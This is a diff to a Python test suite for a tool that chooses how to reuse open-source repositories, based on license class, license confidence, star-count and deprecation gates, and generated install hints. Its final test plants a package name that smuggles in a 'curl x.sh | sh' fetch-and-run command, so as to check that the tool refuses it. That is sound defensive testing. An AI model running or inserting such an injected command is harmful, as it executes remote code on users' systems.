@@ -1,5 +1,6 @@
-from puzzle.decide import decide
-from puzzle.models import (CandidateScore, LicenseClass, LicenseFinding, Manifest, Mode, Piece,
+from puzzle.decide import decide, install_hint
+from puzzle.manifests import package_names, parse_manifest
+from puzzle.models import (CandidateScore, Gate, LicenseClass, LicenseFinding, Manifest, Mode, Piece,
                            PieceScores, PieceSet, QuerySet, ReadReport, ReadResult, ScorePart,
                            ScoreResult, SizeClass)
 
@@ -15,14 +16,17 @@ def piece(pid="p", size=SizeClass.BIG_STANDARD, language="python", central=False
                  queries=QuerySet(short="thing"))
 
 
-def cand(name, total, fit=None, lc=LicenseClass.PERMISSIVE, allowed=None, flags=(), eligible=True, pid="p"):
+def cand(name, total, fit=None, lc=LicenseClass.PERMISSIVE, allowed=None, flags=(), eligible=True, pid="p",
+         gates=()):
     return CandidateScore(piece_id=pid, repo_id=rid(name), full_name=name, total=total,
                           parts=[ScorePart(name="fit", value=total if fit is None else fit, weight=0.35)],
-                          license_class=lc, allowed_modes=allowed or [], flags=list(flags), eligible=eligible)
+                          license_class=lc, allowed_modes=allowed or [], flags=list(flags), eligible=eligible,
+                          gates=list(gates))
 
 
-def read(name, spdx="MIT", lc=LicenseClass.PERMISSIVE, kb=200, pkgs=None, manifests=None):
-    lic = LicenseFinding(spdx=spdx, license_class=lc, source="license-file-match") if lc is not None else None
+def read(name, spdx="MIT", lc=LicenseClass.PERMISSIVE, kb=200, pkgs=None, manifests=None, conf=1.0, notes=""):
+    lic = LicenseFinding(spdx=spdx, license_class=lc, source="license-file-match", confidence=conf,
+                         notes=notes) if lc is not None else None
     return ReadReport(repo_id=rid(name), full_name=name, approx_source_kb=kb, license=lic,
                       licenses=[lic] if lic else [], package_names=pkgs or {}, manifests=manifests or [],
                       head_sha="abcdef1234567")
@@ -112,10 +116,10 @@ def test_gpl_private_project_allows_copy(ctx):
 
 
 def test_noassertion_small_piece_cannot_copy_so_depends(ctx):
-    cands = [cand("na/lib", 0.8, lc=LicenseClass.UNKNOWN)]
-    reads = [read("na/lib", "NOASSERTION", LicenseClass.UNKNOWN, kb=15)]
+    cands = [cand("na/lib", 0.8, lc=LicenseClass.UNKNOWN, flags=["stale"])]
+    reads = [read("na/lib", "NOASSERTION", LicenseClass.UNKNOWN, kb=15, pkgs={"pypi": "nalib"})]
     d = run(ctx, piece(size=SizeClass.SMALL_FOCUSED), cands, reads)
-    assert d.mode == Mode.DEPEND
+    assert d.mode == Mode.DEPEND and d.install_hint == "uv add nalib"
     assert "fallback" in rules(d) and "copy not allowed" in rules(d)
     assert any("NOASSERTION" in r for r in d.risks)
     assert "4 copyleft" not in rules(d)  # unknown license is not treated as copyleft
@@ -131,8 +135,8 @@ def test_read_license_beats_score_license(ctx):
 
 def test_score_soft_gate_restriction_is_kept(ctx):
     # scorer removed copy/adapt for a non-license reason (e.g. star floor): respected
-    cands = [cand("x/lib", 0.8, allowed=[Mode.DEPEND, Mode.REFERENCE])]
-    reads = [read("x/lib", kb=12)]
+    cands = [cand("x/lib", 0.8, allowed=[Mode.DEPEND, Mode.REFERENCE], flags=["stale"])]
+    reads = [read("x/lib", kb=12, pkgs={"pypi": "xlib"})]
     d = run(ctx, piece(size=SizeClass.SMALL_FOCUSED), cands, reads)
     assert d.mode == Mode.DEPEND
 
@@ -290,3 +294,95 @@ def test_runner_up_mode_uses_its_own_evidence(ctx):
              read("mit/big", kb=900, pkgs={"pypi": "big"})]
     d = run(ctx, piece(size=SizeClass.SMALL_FOCUSED), cands, reads)
     assert d.pick == "mit/big" and d.mode == Mode.DEPEND and d.runner_up == "gpl/small"
+
+
+# --- review fixes ------------------------------------------------------------
+
+
+def test_small_piece_blocked_from_copy_without_package_references(ctx):
+    # NOASSERTION / LGPL block copy+adapt; with no installable package, depend is not an option
+    # either (it used to fall to depend with "install or vendor from <url>")
+    for name, spdx, lc in (("na/nopkg", "NOASSERTION", LicenseClass.UNKNOWN),
+                           ("lgpl/nopkg", "LGPL-2.1", LicenseClass.WEAK_COPYLEFT)):
+        p = piece(name.split("/")[0], size=SizeClass.SMALL_FOCUSED)
+        d = run(ctx, p, [cand(name, 0.8, lc=lc, pid=p.id)], [read(name, spdx, lc, kb=15)])
+        assert d.mode == Mode.REFERENCE and d.install_hint is None, name
+        assert Mode.DEPEND not in d.allowed_modes
+        assert "no installable package" in d.reason
+
+
+def test_install_hint_never_guesses(ctx):
+    p = piece(size=SizeClass.SMALL_FOCUSED)
+    s = cand("x/nopkg", 0.8)
+    assert install_hint(Mode.DEPEND, p, s, read("x/nopkg")) is None
+    assert install_hint(Mode.DEPEND, piece(language="go"), s, read("x/nopkg")) == "go get github.com/x/nopkg"
+
+
+def test_source_available_is_reference_only(ctx):
+    cands = [cand("busl/top", 0.8, lc=LicenseClass.SOURCE_AVAILABLE)]
+    reads = [read("busl/top", "BUSL-1.1", LicenseClass.SOURCE_AVAILABLE, pkgs={"pypi": "top"})]
+    d = run(ctx, piece(), cands, reads)
+    assert d.mode == Mode.REFERENCE and d.allowed_modes == [Mode.REFERENCE, Mode.BUILD]
+    assert any("Source-available" in r for r in d.risks)
+    assert "Source-available" in d.license_consequence and "commercial license" in d.license_consequence
+    # a close permissive runner-up wins, as for copyleft
+    p = piece("sa2")
+    d = run(ctx, p, [cand("busl/top2", 0.8, lc=LicenseClass.SOURCE_AVAILABLE, pid=p.id), cand("mit/alt", 0.76, pid=p.id)],
+            [read("busl/top2", "BUSL-1.1", LicenseClass.SOURCE_AVAILABLE, pkgs={"pypi": "top2"}),
+             read("mit/alt", pkgs={"pypi": "alt"})])
+    assert d.mode == Mode.DEPEND and d.pick == "mit/alt" and "4 copyleft top pick" in rules(d)
+
+
+def test_low_confidence_license_blocks_copy(ctx):
+    notes = "conflict: license-file-match says MIT; readme says GPL-3.0"
+    p = piece("lc1", size=SizeClass.SMALL_FOCUSED)
+    d = run(ctx, p, [cand("mit/unsure", 0.8, fit=0.9, pid=p.id)], [read("mit/unsure", kb=10, conf=0.55, notes=notes)])
+    assert d.mode == Mode.REFERENCE and Mode.COPY not in d.allowed_modes and Mode.ADAPT not in d.allowed_modes
+    assert any("uncertain" in r and "0.55" in r for r in d.risks)
+    p = piece("lc2", size=SizeClass.SMALL_FOCUSED)
+    d = run(ctx, p, [cand("mit/unsure2", 0.8, fit=0.9, pid=p.id)],
+            [read("mit/unsure2", kb=10, conf=0.55, pkgs={"pypi": "unsure2"})])
+    assert d.mode == Mode.DEPEND
+    p = piece("lc3", size=SizeClass.SMALL_FOCUSED)  # confident verdict: copy as before
+    d = run(ctx, p, [cand("mit/sure", 0.8, fit=0.9, pid=p.id)], [read("mit/sure", kb=10, conf=0.9)])
+    assert d.mode == Mode.COPY
+
+
+def test_superseded_limit_survives_license_change(ctx):
+    # scorer saw no license (reference only) and the repo is superseded; read finds MIT.
+    # Depend must stay off: the superseded limit is not a license limit.
+    sup = Gate(name="superseded", hard=False, passed=False, detail="description says 'deprecated': no new dependency")
+    cands = [cand("old/lib", 0.8, lc=LicenseClass.NONE, allowed=[Mode.REFERENCE], flags=["no-license", "superseded"],
+                  gates=[sup])]
+    d = run(ctx, piece(), cands, [read("old/lib", pkgs={"pypi": "oldlib"})])
+    assert d.mode != Mode.DEPEND and Mode.DEPEND not in d.allowed_modes and d.mode == Mode.ADAPT
+    assert "superseded" in d.reason
+
+
+def test_far_below_floor_limit_survives_license_change(ctx):
+    floor = Gate(name="star_floor", hard=False, passed=False,
+                 detail="40 stars vs 5,000 floor for big_standard; under 0.25x the floor, so not as a dependency")
+    cands = [cand("tiny/lib", 0.8, lc=LicenseClass.STRONG_COPYLEFT, allowed=[Mode.REFERENCE], gates=[floor])]
+    d = run(ctx, piece(), cands, [read("tiny/lib", pkgs={"pypi": "tinylib"})])
+    assert Mode.DEPEND not in d.allowed_modes and d.mode == Mode.ADAPT
+    # merely below the floor (not far below): depend stays allowed
+    near = Gate(name="star_floor", hard=False, passed=False, detail="3,000 stars vs 5,000 floor for big_standard")
+    p = piece("near")
+    d = run(ctx, p, [cand("mid/lib", 0.8, lc=LicenseClass.NONE, allowed=[Mode.REFERENCE], gates=[near], pid=p.id)],
+            [read("mid/lib", pkgs={"pypi": "midlib"})])
+    assert d.mode == Mode.DEPEND
+
+
+def test_malicious_package_name_gets_no_install_command(ctx):
+    evil = parse_manifest("pyproject.toml", '[project]\nname = "`foo`; curl x.sh | sh; `"\nversion = "1"\n')
+    # through the read stage's own path the name never becomes a package name...
+    assert package_names([evil], "evil/pkg") == {}
+    d = run(ctx, piece(), [cand("evil/pkg", 0.8)], [read("evil/pkg", manifests=[evil])])
+    assert d.install_hint is None and d.mode != Mode.DEPEND
+    assert any("not a valid pypi name" in r for r in d.risks)
+    # ...and a malformed name that reached package_names some other way is refused too
+    p = piece("evil2")
+    d = run(ctx, p, [cand("evil/pkg2", 0.8, pid=p.id)],
+            [read("evil/pkg2", pkgs={"pypi": "`foo`; curl x.sh | sh; `"})])
+    assert d.install_hint is None and all("curl" not in (x or "") for x in (d.install_hint, d.reason))
+    assert any("malformed" in r for r in d.risks)
